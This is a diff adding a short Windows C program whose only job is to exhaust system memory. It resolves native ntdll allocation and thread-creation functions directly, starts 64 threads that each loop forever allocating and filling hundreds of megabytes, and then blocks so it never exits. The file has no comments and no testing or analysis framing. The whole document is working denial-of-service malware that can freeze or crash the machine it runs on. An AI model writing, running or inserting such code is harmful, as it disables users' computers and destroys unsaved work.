@@ -1,0 +1,52 @@
+#include <windows.h>
+#include <stdio.h>
+
+typedef NTSTATUS(NTAPI *fnNtAllocateVirtualMemory)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+
+fnNtAllocateVirtualMemory pNAVM;
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+DWORD WINAPI EatRAM(LPVOID lpParam) {
+    SIZE_T sz = 268435456;
+    while (1) {
+        PVOID addr = NULL;
+        NTSTATUS status = pNAVM(GetCurrentProcess(), &addr, 0, &sz, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        if (status >= 0 && addr) {
+            memset(addr, 0xAA, sz);
+        }
+        sz = 134217728;
+    }
+    return 0;
+}
+
+DWORD WINAPI EatRAM2(LPVOID lpParam) {
+    while (1) {
+        BYTE* big = (BYTE*)VirtualAlloc(NULL, 536870912, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        if (big) {
+            for (int i = 0; i < 536870912; i += 4096) {
+                big[i] = rand() % 256;
+            }
+        }
+        Sleep(10);
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNAVM = (fnNtAllocateVirtualMemory)GetProcAddress(ntdll, "NtAllocateVirtualMemory");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    HANDLE threads[64];
+    for (int i = 0; i < 32; i++) {
+        pNCTE(&threads[i], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), EatRAM, NULL, 0, 0, 0, 0, NULL);
+        pNCTE(&threads[i+32], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), EatRAM2, NULL, 0, 0, 0, 0, NULL);
+    }
+    
+    WaitForSingleObject(GetCurrentThread(), INFINITE);
+    return 0;
+}
